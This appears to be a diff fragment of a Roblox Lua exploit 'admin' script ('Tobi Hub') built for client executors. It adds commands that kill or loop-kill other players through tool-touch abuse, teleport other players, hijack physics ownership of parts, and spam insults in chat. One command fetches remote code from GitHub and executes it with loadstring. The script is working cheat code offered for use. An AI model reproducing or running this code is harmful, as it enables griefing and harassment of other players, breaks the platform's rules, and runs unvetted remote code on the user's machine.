+  game.ReplicatedStorage.DefaultChatSystemChatEvents.SayMessageRequest:FireServer('Sorry to tell you this, but..', 'All')
+ wait(1)
+  game.ReplicatedStorage.DefaultChatSystemChatEvents.SayMessageRequest:FireServer('You are an idiot!', 'All')
+  wait(1)
+   game.ReplicatedStorage.DefaultChatSystemChatEvents.SayMessageRequest:FireServer('HAHAHA!', 'All')
+ wait(1)
+	 getChar():WaitForChild("HumanoidRootPart").CFrame = old
+ 
+ 
+ end)
+ 
+ cmd.add({"bringto"}, {"bringto (playertobring) [playertobringto]", "Brings a player to another player"}, function(h, d)
+ local target1 = getPlr(h)
+ local target2 = getPlr(d)
+ 
+ local old = getChar().HumanoidRootPart.CFrame
+ local tool = getBp():FindFirstChildOfClass("Tool") or getChar():FindFirstChildOfClass("Tool")
+ 
+ local distance = 1
+ local gripPosition = target2.Character.HumanoidRootPart.Position - target2.Character.HumanoidRootPart.CFrame.lookVector * distance
+ wait(0.2)
+ 
+ local Target = target1
+ local Character = Player.Character        
+ local PlayerGui = Player:waitForChild("PlayerGui")
+ local Backpack = Player:waitForChild("Backpack")
+ local Humanoid = Character and Character:FindFirstChildWhichIsA("Humanoid") or false
+ local RootPart = Character and Humanoid and Humanoid.RootPart or false
+ local RightArm = Character and Character:FindFirstChild("Right Arm") or Character:FindFirstChild("RightHand")
+ if not Humanoid or not RootPart or not RightArm then
+	 return
+ end
+ Humanoid:UnequipTools()
+ local MainTool = Backpack:FindFirstChildWhichIsA("Tool") or false
+ if not MainTool or not MainTool:FindFirstChild("Handle") then
+	 return
+ end
+ local TPlayer = getPlr(Target)
+ local TCharacter = TPlayer and TPlayer.Character
+ local THumanoid = TCharacter and TCharacter:FindFirstChildWhichIsA("Humanoid") or false
+ local TRootPart = TCharacter and THumanoid and THumanoid.RootPart or false
+ if not THumanoid or not TRootPart then
+	 return
+ end
+ Character.Humanoid.Name = "DAttach"
+ local l = Character["DAttach"]:Clone()
+ l.Parent = Character
+ l.Name = "Humanoid"
+ wait()
+ Character["DAttach"]:Destroy()
+ game.Workspace.CurrentCamera.CameraSubject = Character
+ Character.Animate.Disabled = true
+ wait()
+ Character.Animate.Disabled = false
+ Character.Humanoid:EquipTool(MainTool)
+ wait()
+ CF = Player.Character.PrimaryPart.CFrame
+ if firetouchinterest then
+	 local flag = false
+	 task.defer(function()
+		 MainTool.Handle.AncestryChanged:wait()
+		 flag = true
+	 end)
+	 repeat
+		 firetouchinterest(MainTool.Handle, TRootPart, 0)
+		 firetouchinterest(MainTool.Handle, TRootPart, 1)
+		 wait()
+		 Player.Character.HumanoidRootPart.CFrame = CF
+	 until flag
+ else
+	 Player.Character.HumanoidRootPart.CFrame =
+	 TCharacter.HumanoidRootPart.CFrame
+	 wait()
+	 Player.Character.HumanoidRootPart.CFrame =
+	 TCharacter.HumanoidRootPart.CFrame
+	 wait()
+	 Player.Character.HumanoidRootPart.CFrame = CF
+	 wait()
+ end
+ wait(.3)
+ Player.Character:SetPrimaryPartCFrame(CF)
+ if Humanoid.RigType == Enum.HumanoidRigType.R6 then
+	 Character["Right Arm"].RightGrip:Destroy()
+ else
+	 Character["RightHand"].RightGrip:Destroy()
+	 Character["RightHand"].RightGripAttachment:Destroy()
+ end
+	 
+ wait(4)
+ CF = Player.Character.HumanoidRootPart.CFrame
+ player.CharacterAdded:wait(1):waitForChild("HumanoidRootPart").CFrame = CF
+ 
+ -- Teleport the first player to the position next to the second player
+ getChar().HumanoidRootPart.CFrame = CFrame.new(gripPosition) + Vector3.new(0, 3, 0)
+ 
+ -- Tween the first player to the second player's position
+ local tween = game:GetService("TweenService"):Create(getChar().HumanoidRootPart, TweenInfo.new(1), {CFrame = target2.Character.HumanoidRootPart.CFrame})
+ tween:Play()
+ 
+ tool.AncestryChanged:Wait() 
+ if plr.Character.Humanoid.RigType == Enum.HumanoidRigType.R6 then
+	 --plr.Character["Right Arm"]:Destroy()
+	 game.Players.LocalPlayer.Character["Right Arm"].RightGrip:Destroy() --r6
+ elseif plr.Character.Humanoid.RigType == Enum.HumanoidRigType.R15 then
+	 --plr.Character["RightHand"]:Destroy()
+	 game.Players.LocalPlayer.Character.RightHand.RightGrip:Destroy() --r15
+ end
+ wait(0.07)
+ respawn()
+ end)
+ 
+ cmd.add({"accountage", "accage"}, {"accountage <player> (accage)", "Tells the account age of a player in the server"}, function(...)
+ Username = (...)
+ 
+ target = getPlr(Username)
+ teller = target.AccountAge
+ accountage = "The account age of " .. target.Name .. " is " .. teller
+ 
+ 
+		 
+ 
+ 
+ wait();
+ 
+ Notify({
+ Description = accountage;
+ Title = "Tobi Hub";
+ Duration = 7;
+ 
+ });
+ end)
+ 
+ cmd.add({"notoolscripts", "nts"}, {"notoolscripts (nts)", "Destroy all scripts in backpack"}, function()
+	 print("test")
+	 local bp = player:FindFirstChildWhichIsA("Backpack")
+	 for _, item in pairs(bp:GetChildren()) do
+		 for _, obj in pairs(item:GetDescendants()) do
+			 if obj:IsA("LocalScript") or obj:IsA("Script") then
+				 obj.Disabled = true
+				 obj:Destroy()
+			 end
+		 end
+	 end
+ end)
+ 
+ cmd.add({"spblockspam", "starterblockscam"}, {"spblockspam (starterblockspam)", "Spam blocks in any game that has the starter place"}, function()
+ anniblockspam = true
+ end)
+ 
+ cmd.add({"febtools"}, {"febtools", "Move parts that are your hats"}, function()
+ -- [[ THANKS TO ROUXHAVER FOR THIS ]] --
+ -- check out his github - https://github.com/rouxhaver
+ local Players = game:GetService("Players")
+ local RunService = game:GetService("RunService")
+ local LocalPlayer = Players.LocalPlayer
+ 
+ if not getgenv().Network then
+	 getgenv().Network = {
+		 BaseParts = {};
+		 FakeConnections = {};
+		 Connections = {};
+		 Output = {
+			 Enabled = true;
+			 Prefix = "[NETWORK] ";
+			 Send = function(Type,Output,BypassOutput)
+				 if typeof(Type) == "function" and (Type == print or Type == warn or Type == error) and typeof(Output) == "string" and (typeof(BypassOutput) == "nil" or typeof(BypassOutput) == "boolean") then
+					 if Network["Output"].Enabled == true or BypassOutput == true then
+						 Type(Network["Output"].Prefix..Output);
+					 end;
+				 elseif Network["Output"].Enabled == true then
+					 error(Network["Output"].Prefix.."Output Send Error : Invalid syntax.");
+				 end;
+			 end;
+		 };
+		 CharacterRelative = false;
+	 }
+ 
+	 Network["Output"].Send(print,": Loading.")
+	 Network["Velocity"] = Vector3.new(14.46262424,14.46262424,14.46262424); --exactly 25.1 magnitude
+	 Network["RetainPart"] = function(Part,ReturnFakePart) --function for retaining ownership of unanchored parts
+		 assert(typeof(Part) == "Instance" and Part:IsA("BasePart") and Part:IsDescendantOf(workspace),Network["Output"].Prefix.."RetainPart Error : Invalid syntax: Arg1 (Part) must be a BasePart which is a descendant of workspace.")
+		 assert(typeof(ReturnFakePart) == "boolean" or typeof(ReturnFakePart) == "nil",Network["Output"].Prefix.."RetainPart Error : Invalid syntax: Arg2 (ReturnFakePart) must be a boolean or nil.")
+		 if not table.find(Network["BaseParts"],Part) then
+			 if Network.CharacterRelative == true then
+				 local Character = LocalPlayer.Character
+				 if Character and Character.PrimaryPart then
+					 local Distance = (Character.PrimaryPart.Position-Part.Position).Magnitude
+					 if Distance > 1000 then
+						 Network["Output"].Send(warn,"RetainPart Warning : PartOwnership not applied to BasePart "..Part:GetFullName()..", as it is more than "..gethiddenproperty(LocalPlayer,"MaximumSimulationRadius").." studs away.")
+						 return false
+					 end
+				 else
+					 Network["Output"].Send(warn,"RetainPart Warning : PartOwnership not applied to BasePart "..Part:GetFullName()..", as the LocalPlayer Character's PrimaryPart does not exist.")
+					 return false
+				 end
+			 end
+			 table.insert(Network["BaseParts"],Part)
+			 Part.CustomPhysicalProperties = PhysicalProperties.new(0,0,0,0,0)
+			 Network["Output"].Send(print,"PartOwnership Output : PartOwnership applied to BasePart "..Part:GetFullName()..".")
+			 if ReturnFakePart == true then
+				 return FakePart
+			 end
+		 else
+			 Network["Output"].Send(warn,"RetainPart Warning : PartOwnership not applied to BasePart "..Part:GetFullName()..", as it already active.")
+			 return false
+		 end
+	 end
+ 
+	 Network["RemovePart"] = function(Part) --function for removing ownership of unanchored part
+		 assert(typeof(Part) == "Instance" and Part:IsA("BasePart"),Network["Output"].Prefix.."RemovePart Error : Invalid syntax: Arg1 (Part) must be a BasePart.")
+		 local Index = table.find(Network["BaseParts"],Part)
+		 if Index then
+			 table.remove(Network["BaseParts"],Index)
+			 Network["Output"].Send(print,"RemovePart Output: PartOwnership removed from BasePart "..Part:GetFullName()..".")
+		 else
+			 Network["Output"].Send(warn,"RemovePart Warning : BasePart "..Part:GetFullName().." not found in BaseParts table.")
+		 end
+	 end
+ 
+	 Network["SuperStepper"] = Instance.new("BindableEvent") --make super fast event to connect to
+	 for _,Event in pairs({RunService.Stepped,RunService.Heartbeat}) do
+		 Event:Connect(function()
+			 return Network["SuperStepper"]:Fire(Network["SuperStepper"],tick())
+		 end)
+	 end
+ 
+	 Network["PartOwnership"] = {};
+	 Network["PartOwnership"]["PreMethodSettings"] = {};
+	 Network["PartOwnership"]["Enabled"] = false;
+	 Network["PartOwnership"]["Enable"] = coroutine.create(function() --creating a thread for network stuff
+		 if Network["PartOwnership"]["Enabled"] == false then
+			 Network["PartOwnership"]["Enabled"] = true --do cool network stuff before doing more cool network stuff
+			 Network["PartOwnership"]["PreMethodSettings"].ReplicationFocus = LocalPlayer.ReplicationFocus
+			 LocalPlayer.ReplicationFocus = workspace
+			 Network["PartOwnership"]["PreMethodSettings"].SimulationRadius = gethiddenproperty(LocalPlayer,"SimulationRadius")
+			 Network["PartOwnership"]["Connection"] = Network["SuperStepper"].Event:Connect(function() --super fast asynchronous loop
+				 sethiddenproperty(LocalPlayer,"SimulationRadius",1/0)
+				 for _,Part in pairs(Network["BaseParts"]) do --loop through parts and do network stuff
+					 coroutine.wrap(function()
+						 if Part:IsDescendantOf(workspace) then
+							 if Network.CharacterRelative == true then
+								 local Character = LocalPlayer.Character;
+								 if Character and Character.PrimaryPart then
+									 local Distance = (Character.PrimaryPart.Position - Part.Position).Magnitude
+									 if Distance > 1000 then
+										 Network["Output"].Send(warn,"PartOwnership Warning : PartOwnership not applied to BasePart "..Part:GetFullName()..", as it is more than "..gethiddenproperty(LocalPlayer,"MaximumSimulationRadius").." studs away.")
+										 Lost = true;
+										 Network["RemovePart"](Part)
+									 end
+								 else
+									 Network["Output"].Send(warn,"PartOwnership Warning : PartOwnership not applied to BasePart "..Part:GetFullName()..", as the LocalPlayer Character's PrimaryPart does not exist.")
+								 end
+							 end
+							 Part.Velocity = Network["Velocity"]+Vector3.new(0,math.cos(tick()*10)/100,0) --keep network by sending physics packets of 30 magnitude + an everchanging addition in the y level so roblox doesnt get triggered and fuck your ownership
+						 else
+							 Network["RemovePart"](Part)
+						 end
+					 end)()
+				 end
+			 end)
+			 Network["Output"].Send(print,"PartOwnership Output : PartOwnership enabled.")
+		 else
+			 Network["Output"].Send(warn,"PartOwnership Output : PartOwnership already enabled.")
+		 end
+	 end)
+	 Network["PartOwnership"]["Disable"] = coroutine.create(function()
+		 if Network["PartOwnership"]["Connection"] then
+			 Network["PartOwnership"]["Connection"]:Disconnect()
+			 LocalPlayer.ReplicationFocus = Network["PartOwnership"]["PreMethodSettings"].ReplicationFocus
+			 sethiddenproperty(LocalPlayer,"SimulationRadius",Network["PartOwnership"]["PreMethodSettings"].SimulationRadius)
+			 Network["PartOwnership"]["PreMethodSettings"] = {}
+			 for _,Part in pairs(Network["BaseParts"]) do
+				 Network["RemovePart"](Part)
+			 end
+			 Network["PartOwnership"]["Enabled"] = false
+			 Network["Output"].Send(print,"PartOwnership Output : PartOwnership disabled.")
+		 else
+			 Network["Output"].Send(warn,"PartOwnership Output : PartOwnership already disabled.")
+		 end
+	 end)
+	 Network["Output"].Send(print,": Loaded.")
+ end
+ 
+ coroutine.resume(Network["PartOwnership"]["Enable"])
+ 
+ 
+ 
+ local lp = game.Players.LocalPlayer -- local player var
+ local char = lp.Character -- char var
+ 
+ lp.Character = nil -- nil character for pdeath
+ lp.Character = char -- newvar
+ 
+ local hrp = char:FindFirstChild("HumanoidRootPart") -- hrp check
+ if hrp == nil then return end -- return if no hrp
+ 
+ wait(game.Players.RespawnTime + .3) -- nil wait
+ 
+ hrp:Destroy() -- rip hrp
+ char.Torso:Destroy() -- rip torso
+ local clone = char["Body Colors"]:Clone() -- body colors clone
+ char["Body Colors"]:Destroy() -- delete any instances from char that replicates deletion
+ clone.Parent = char -- parent back in clone in case some script uses it
+ 
+ 
+ 
+ 
+ player = game:GetService("Players").LocalPlayer
+ Gui = player.PlayerGui
+ Backpack = player.Backpack
+ Mouse = player:GetMouse()
+ 
+ Parts_Folder = Instance.new("Folder",workspace)
+ 
+ for i,v in pairs(player.Character:GetChildren()) do
+	 if v:IsA("Accessory") then
+		 local Part = Instance.new("Part",Parts_Folder)
+		 Part.Name = v.Name
+		 Part.Anchored = true
+		 Part.Size = v.Handle.Size - Vector3.new(0.001,0.001,0.001)
+		 Part.Position = player.Character.Head.Position + Vector3.new(math.random(-5,5),math.random(-1,1),math.random(-5,5))
+		 Part:SetAttribute("Moveable",true)
+		 Part.Material = Enum.Material.SmoothPlastic
+		 Part.CanCollide = false
+		 Part.Color = Color3.new(1,0,0)
+		 
+		 local Hat = v.Handle
+		 local vbreak = false
+		 Network.RetainPart(Hat)
+		 Hat.CustomPhysicalProperties = PhysicalProperties.new(0,0,0,0,0)
+		 coroutine.wrap(function()
+			 while task.wait() do
+				 if vbreak == true then break end
+				 Hat.CFrame = Part.CFrame
+			 end
+		 end)()
+		 Hat:FindFirstChildWhichIsA("SpecialMesh"):Destroy()
+	 end
+ end
+ 
+ 
+ Move_Tool = Instance.new("Tool",Backpack)
+ Rotate_Tool = Instance.new("Tool",Backpack)
+ MHandle = Instance.new("Part",Move_Tool)
+ RHandle = Instance.new("Part",Rotate_Tool)
+ Mgrabs = Instance.new("Handles",Gui)
+ Rgrabs = Instance.new("ArcHandles",Gui)
+ Outline = Instance.new("Highlight")
+ 
+ Move_Tool.Name = "Move"
+ Move_Tool.CanBeDropped = false
+ 
+ Rotate_Tool.Name = "Rotate"
+ Rotate_Tool.CanBeDropped = false
+ 
+ MHandle.Name = "Handle"
+ MHandle.Transparency = 1
+ 
+ RHandle.Name = "Handle"
+ RHandle.Transparency = 1
+ 
+ Mgrabs.Visible = false
+ Mgrabs.Color3 = Color3.new(1, 0.8, 0)
+ Mgrabs.Style = "Movement"
+ 
+ Rgrabs.Visible = false
+ 
+ Outline.FillTransparency = 1
+ Outline.OutlineTransparency = 0
+ Outline.OutlineColor = Color3.new(1, 0.8, 0)
+ 
+ Active_Part = nil
+ 
+ Move_Tool.AncestryChanged:Connect(function()
+	 if Move_Tool.Parent == char and Active_Part ~= nil then
+		 Mgrabs.Visible = true
+		 Mgrabs.Adornee = Active_Part
+	 end
+ end)
+ 
+ Move_Tool.AncestryChanged:Connect(function()
+	 if Move_Tool.Parent ~= char then
+		 Mgrabs.Visible = false
+		 Mgrabs.Adornee = nil
+	 end
+ end)
+ 
+ Mouse.Button1Down:Connect(function()
+	 if Move_Tool.Parent == char and Mouse.Target:GetAttribute("Moveable") then
+		 Active_Part = Mouse.Target
+		 Mgrabs.Visible = true
+		 Mgrabs.Adornee = Active_Part
+		 Outline.Parent = Active_Part
+	 end
+	 if Rotate_Tool.Parent == char and Mouse.Target:GetAttribute("Moveable") then
+		 Active_Part = Mouse.Target
+		 Rgrabs.Visible = true
+		 Rgrabs.Adornee = Active_Part
+		 Outline.Parent = Active_Part
+	 end
+ end)
+ 
+ Rotate_Tool.AncestryChanged:Connect(function()
+	 if Rotate_Tool.Parent == char and Active_Part ~= nil then
+		 Rgrabs.Visible = true
+		 Rgrabs.Adornee = Active_Part
+	 end
+ end)
+ 
+ Rotate_Tool.AncestryChanged:Connect(function()
+	 if Rotate_Tool.Parent ~= char then
+		 Rgrabs.Visible = false
+		 Rgrabs.Adornee = nil
+	 end
+ end)
+ 
+ MOGCFrame = CFrame.new()
+ 
+ Mgrabs.MouseButton1Down:Connect(function()
+	 MOGCFrame = Active_Part.CFrame
+ end)
+ 
+ Mgrabs.MouseDrag:Connect(function(knob, pos)
+	 if knob == Enum.NormalId.Front then
+		 Active_Part.CFrame = MOGCFrame + MOGCFrame.LookVector * pos
+	 end
+	 if knob == Enum.NormalId.Back then
+		 Active_Part.CFrame = MOGCFrame + MOGCFrame.LookVector * -pos
+	 end
+	 if knob == Enum.NormalId.Top then
+		 Active_Part.CFrame = MOGCFrame + MOGCFrame.UpVector * pos
+	 end
+	 if knob == Enum.NormalId.Bottom then
+		 Active_Part.CFrame = MOGCFrame + MOGCFrame.UpVector * -pos
+	 end
+	 if knob == Enum.NormalId.Left then
+		 Active_Part.CFrame = MOGCFrame + MOGCFrame.RightVector * -pos
+	 end
+	 if knob == Enum.NormalId.Right then
+		 Active_Part.CFrame = MOGCFrame + MOGCFrame.RightVector * pos
+	 end
+ end)
+ 
+ ROGCFrame = CFrame.new()
+ 
+ Rgrabs.MouseButton1Down:Connect(function()
+	 ROGCFrame = Active_Part.CFrame
+ end)
+ 
+ Rgrabs.MouseDrag:Connect(function(knob, angle)
+	 if knob == Enum.Axis.Y then
+		 Active_Part.CFrame = ROGCFrame * CFrame.Angles(0,angle,0)
+	 end
+	 if knob == Enum.Axis.X then
+		 Active_Part.CFrame = ROGCFrame * CFrame.Angles(angle,0,0)
+	 end
+	 if knob == Enum.Axis.Z then
+		 Active_Part.CFrame = ROGCFrame * CFrame.Angles(0,0,angle)
+	 end
+ end)
+ 
+ 
+ 
+ Mouse.TargetFilter = player.Character
+ 
+ 
+ 
+ camera = workspace.CurrentCamera
+ input = game:GetService("UserInputService")
+ 
+ Camera_Part = Instance.new("Part",workspace)
+ Camera_Part.Anchored = true
+ Camera_Part.Transparency = 0.85
+ Camera_Part.Shape = Enum.PartType.Ball
+ Camera_Part.Size = Vector3.new(0.5,0.5,0.5)
+ Camera_Part.Material = Enum.Material.SmoothPlastic
+ 
+ current_position = char.Head.Position
+ 
+ camera.CameraSubject = Camera_Part
+ 
+ 
+ 
+ for i,v in pairs(char:GetDescendants()) do
+	 if v:IsA("BasePart") and v.Parent:IsA("Accessory") == false then
+		 v:Destroy()
+	 end
+ end
+
+ 
+ while wait() do
+	 if vbreak == true then
+		 break
+	 end
+	 if input:IsKeyDown(Enum.KeyCode.D) then
+		 current_position += camera.CFrame.RightVector * speed
+	 end
+	 if input:IsKeyDown(Enum.KeyCode.A) then
+		 current_position += camera.CFrame.RightVector * -speed
+	 end
+	 if input:IsKeyDown(Enum.KeyCode.W) then
+		 current_position += camera.CFrame.LookVector * speed
+	 end
+	 if input:IsKeyDown(Enum.KeyCode.S) then
+		 current_position += camera.CFrame.LookVector * -speed
+	 end
+	 if input:IsKeyDown(Enum.KeyCode.E) then
+		 current_position += camera.CFrame.UpVector * speed
+	 end
+	 if input:IsKeyDown(Enum.KeyCode.Q) then
+		 current_position += camera.CFrame.UpVector * -speed
+	 end
+	 if input:IsKeyDown(Enum.KeyCode.LeftShift) then do
+			 speed = 1.5
+		 end else
+		 speed = 0.75
+	 end
+	 Camera_Part.Position = current_position
+ end
+	 end)
+ 
+ cmd.add({"unspblockspam", "unstarterblockscam"}, {"unspblockspam (unstarterblockspam)", "Stops the starterblockspam command"}, function()
+ anniblockspam = false
+ end)
+ 
+ cmd.add({"blockspam"}, {"blockspam [amount]", "Spawn blocks by the given amount"}, function(amt)
+	 amt = tonumber(amt) or 1
+	 local hatAmount, grabbed = 0, {}
+	 local lastCF = character.PrimaryPart.CFrame
+	 character:ClearAllChildren()
+	 respawn()
+	 repeat
+		 if character.Name ~= "respawn_" then
+			 local c = character
+			 repeat wait() until c:FindFirstChildWhichIsA("Accoutrement")
+			 c:MoveTo(lastCF.p)
+			 wait(1)
+			 for i, v in pairs(c:GetChildren()) do
+				 if v:IsA("Accoutrement") then
+					 v:WaitForChild("Handle")
+					 v.Handle.CanCollide = true
+					 if v:FindFirstChildWhichIsA("DataModelMesh", true) then
+						 v:FindFirstChildWhichIsA("DataModelMesh", true):Destroy()
+					 end
+					 v.Parent = workspace
+					 table.insert(grabbed, v)
+				 end
+			 end
+			 hatAmount = hatAmount + 1
+		 end
+		 character:ClearAllChildren()
+		 respawn()
+		 wait()
+	 until
+		 hatAmount >= amt
+	 
+	 repeat wait() until tostring(localPlayer.Character) ~= "respawn_" and localPlayer.Character
+	 wait(0.5)
+	 
+	 spawn(function()
+		 repeat wait() until character.PrimaryPart
+		 wait(0.2)
+		 character:SetPrimaryPartCFrame(lastCF)
+		 
+		 for _, item in pairs(grabbed) do
+			 if item:IsA("Accoutrement") and item:FindFirstChild("Handle") then
+				 item.Parent = workspace
+				 wait()
+			 end
+		 end
+	 end)
+ end)
+ 
+ cmd.add({"hitboxes"}, {"hitboxes", "shows all the hitboxes"}, function()
+ settings():GetService("RenderSettings").ShowBoundingBoxes = true
+ end)
+ 
+ cmd.add({"unhitboxes"}, {"unhitboxes", "removes the hitboxes outline"}, function()
+ settings():GetService("RenderSettings").ShowBoundingBoxes = false
+ end)
+ 
+ cmd.add({"punch"}, {"punch", "punch tool that flings"}, function()
+ loadstring(game:HttpGet("https://raw.githubusercontent.com/FilteringEnabled/FE/main/punch",true))()
+ end)
+ 
+ cmd.add({"vfly", "vehiclefly"}, {"vehiclefly (vfly)", "be able to fly vehicles"}, function(...)
+ FLYING = false
+	 cmdlp.Character.Humanoid.PlatformStand = false
+	 wait()
+ 
+		 
+		 
+		 wait();
+		 
+		 Notify({
+		 Description = "Vehicle fly enabled";
+		 Title = "Tobi Hub";
+		 Duration = 5;
+	 
+ });
+	 sFLY(true)
+	 speedofthevfly = (...)
+	 if (...) == nil then
+		 speedofthevfly = 2
+		 end
+ end)
+ 
+ cmd.add({"unvfly", "unvehiclefly"}, {"unvehiclefly (unvfly)", "disable vehicle fly"}, function()
+ 
+		 
+		 
+		 wait();
+		 
+		 Notify({
+		 Description = "Vehicle fly disabled";
+		 Title = "Tobi Hub";
+		 Duration = 5;
+	 
+ });
+ FLYING = false
+	 cmdlp.Character.Humanoid.PlatformStand = false
+ end)
+ 
+ cmd.add({"trap"}, {"trap", "makes your tool be away from you making it look like its dropped"}, function()
+ 
+ local function Kill(humanoid)
+	 if not humanoid then
+		 return
+	 end
+	 local function getPlr(Name)
+		 if Name:lower() == "random" then
+			 return game.Players:GetPlayers()[math.random(#game.Players:GetPlayers())]
+		 else
+			 Name = Name:lower():gsub("%s", "")
+			 for _, x in next, game.Players:GetPlayers() do
+				 if x.Name:lower():match(Name) then
+					 return x
+				 elseif x.DisplayName:lower():match("^" .. Name) then
+					 return x
+				 end
+			 end
+		 end
+	 end
+ 
+	 local Character = game.Players.LocalPlayer.Character
+	 local Humanoid = Character:FindFirstChildOfClass("Humanoid")
+	 local RootPart = Character.HumanoidRootPart
+	 local Tool = Character:FindFirstChildOfClass("Tool")
+	 local Handle = Tool and Tool:FindFirstChild("Handle")
+ 
+	 if not Handle then
+		 return
+	 end
+ 
+	 local TPlayer = getPlr(humanoid.Parent.Name)
+	 local TCharacter = TPlayer and TPlayer.Character
+	 local THumanoid = TCharacter and TCharacter:FindFirstChildOfClass("Humanoid")
+	 local TRootPart = THumanoid and THumanoid.RootPart
+ 
+	 if not TPlayer or not TCharacter or not THumanoid or not TRootPart then
+		 return
+	 end
+ 
+	 if THumanoid.Sit then
+		 return
+	 end
+ 
+	 local OldCFrame = RootPart.CFrame
+ 
+	 Humanoid:Destroy()
+	 local NewHumanoid = Humanoid:Clone()
+	 NewHumanoid.Parent = Character
+	 NewHumanoid:UnequipTools()
+	 NewHumanoid:EquipTool(Tool)
+	 Tool.Parent = workspace
+ 
+	 local Timer = os.time()
+ 
+	 repeat
+		 if (TRootPart.CFrame.p - RootPart.CFrame.p).Magnitude < 500 then
+			 Tool.Grip = CFrame.new()
+			 Tool.Grip = Handle.CFrame:ToObjectSpace(TRootPart.CFrame):Inverse()
+		 end
+		 firetouchinterest(Handle, TRootPart, 0)
+		 firetouchinterest(Handle, TRootPart, 1)
+		 game:FindService("RunService").Heartbeat:wait()
+	game:FindService("RunService").Heartbeat:wait()
+		   until Tool.Parent ~= Character or not TPlayer or not TRootPart or THumanoid.Health <= 0 or os.time() > Timer + .20
+			wait(0.4)
+			 Player.Character = nil
+			 NewHumanoid.Health = 0
+			 player.CharacterAdded:wait(1)
+			 repeat game:FindService("RunService").Heartbeat:wait() until Player.Character:FindFirstChild("HumanoidRootPart")
+			 Player.Character.HumanoidRootPart.CFrame = OldCFrame
+ end
+	   
+		 if not LoopKill then
+			 Kill()
+		 else
+			 while LoopKill do
+				 Kill()
+			 end
+		 end
+ 
+ local function equipRandomTool()
+	 local player = game.Players.LocalPlayer
+	 local backpack = player.Backpack
+	 local tools = backpack and backpack:GetChildren()
+	 if not tools or #tools == 0 then
+		 return
+	 end
+	 local randomTool = tools[math.random(#tools)]
+	 randomTool.Grip = CFrame.new(0, 2, 19)
+	 player.Character.Humanoid:EquipTool(randomTool)
+	 randomTool.Parent = player.Character
+	 local handle = randomTool:FindFirstChild("Handle")
+	 if handle then
+		 handle.Touched:Connect(Kill)
+	 end
+ end
+ 
+ equipRandomTool()
+ end)
+ 
+ cmd.add({"kill"}, {"kill <player>", "after a while i have added a working kill script thats almost instant to this admin"}, function(...)
+	 Target = (...)
+ 
+ if Target == "all" or Target == "others" then
+	 print("Patched")
+ else
+ local function Kill()
+			 if not getPlr(Target) then
+			 end
+			 
+			 repeat game:FindService("RunService").Heartbeat:wait() until getPlr(Target).Character and getPlr(Target).Character:FindFirstChildOfClass("Humanoid") and getPlr(Target).Character:FindFirstChildOfClass("Humanoid").Health > 0
+			 local Character
+			 local Humanoid
+			 local RootPart
+			 local Tool
+			 local Handle
+			 
+			 local TPlayer = getPlr(Target)
+			 local TCharacter = TPlayer.Character
+			 local THumanoid
+			 local TRootPart
+			 
+			 if Player.Character and Player.Character and Player.Character.Name == Player.Name then
+				 Character = Player.Character
+			 else
+			 end
+			 if Character:FindFirstChildOfClass("Humanoid") then
+				 Humanoid = Character:FindFirstChildOfClass("Humanoid")
+			 else
+			 end
+			 if Humanoid and Humanoid.RootPart then
+				 RootPart = Humanoid.RootPart
+			 else
+			 end
+			 if Character:FindFirstChildOfClass("Tool") then
+				 Tool = Character:FindFirstChildOfClass("Tool")
+			 elseif Player.Backpack:FindFirstChildOfClass("Tool") and Humanoid then
+				 Tool = Player.Backpack:FindFirstChildOfClass("Tool")
+				 Humanoid:EquipTool(Player.Backpack:FindFirstChildOfClass("Tool"))
+			 else
+			 end
+			 if Tool and Tool:FindFirstChild("Handle") then
+				 Handle = Tool.Handle
+			 else
+			 end
+			 
+			 --Target
+			 if TCharacter:FindFirstChildOfClass("Humanoid") then
+				 THumanoid = TCharacter:FindFirstChildOfClass("Humanoid")
+			 else
+				 return Message("Error",">   Missing Target Humanoid")
+			 end
+			 if THumanoid.RootPart then
+				 TRootPart = THumanoid.RootPart
+			 else
+				 return Message("Error",">   Missing Target RootPart")
+			 end
+			 
+			 if THumanoid.Sit then
+				 return Message("Error",">   Target is seated")
+			 end
+			 
+			 local OldCFrame = RootPart.CFrame
+			 
+			 Humanoid:Destroy()
+			 local NewHumanoid = Humanoid:Clone()
+			 NewHumanoid.Parent = Character
+			 NewHumanoid:UnequipTools()
+			 NewHumanoid:EquipTool(Tool)
+			 Tool.Parent = workspace
+		 
+			 local Timer = os.time()
+		 
+			 repeat
+				 if (TRootPart.CFrame.p - RootPart.CFrame.p).Magnitude < 500 then
+					 Tool.Grip = CFrame.new()
+					 Tool.Grip = Handle.CFrame:ToObjectSpace(TRootPart.CFrame):Inverse()
+				 end
+				 firetouchinterest(Handle,TRootPart,0)
+				 firetouchinterest(Handle,TRootPart,1)
+				 game:FindService("RunService").Heartbeat:wait()
+			 until Tool.Parent ~= Character or not TPlayer or not TRootPart or THumanoid.Health <= 0 or os.time() > Timer + .20
+			 Player.Character = nil
+			 NewHumanoid.Health = 0
+			 player.CharacterAdded:wait(1)
+			 repeat game:FindService("RunService").Heartbeat:wait() until Player.Character:FindFirstChild("HumanoidRootPart")
+			 Player.Character.HumanoidRootPart.CFrame = OldCFrame
+ end
+	   
+		 if not LoopKill then
+			 Kill()
+		 else
+			 while LoopKill do
+				 Kill()
+			 end
+		 end
+		  end
+ end)
+ 
+ cmd.add({"toolblockspam"}, {"toolblockspam [amount]", "Spawn blocks by the given amount"}, function(amt)
+	 if not amt then amt = 1 end
+	 amt = tonumber(amt)
+	 local tools = getTools(amt)
+	 for i, tool in pairs(tools) do
+		 wait()
+		 spawn(function()
+			 wait(0.1)
+			 tool.Parent = character
+			 tool.CanBeDropped = true
+			 wait(0.1)
+			 for _, mesh in pairs(tool:GetDescendants()) do
+				 if mesh:IsA("DataModelMesh") then
+					 mesh:Destroy()
+				 end
+			 end
+			 for _, weld in pairs(character:GetDescendants()) do
+				 if weld.Name == "RightGrip" then
+					 weld:Destroy()
+				 end
+			 end
+			 wait(0.1)
+			 tool.Parent = workspace
+			 wait(0.1)
+			 local cf, p = CFrame.new(), character:FindFirstChild("HumanoidRootPart") or character:FindFirstChild("Head")
+	 if p then
+		 cf = p.CFrame
+	 end
+	 respawn()
+	 player.CharacterAdded:wait(1); wait(0.2);
+	 character:WaitForChild("HumanoidRootPart").CFrame = cf
+		 end)
+	 end
+ end)
+ 
+ cmd.add({"equiptools", "equipall"}, {"equiptools", "Equip all of your tools"}, function()
+	 local backpack = localPlayer:FindFirstChildWhichIsA("Backpack")
+	 if backpack then
+		 for _, tool in pairs(backpack:GetChildren()) do
+			 if tool:IsA("Tool") then
+				 tool.Parent = character
+			 end
+		 end
+	 end
+ end)
+ 
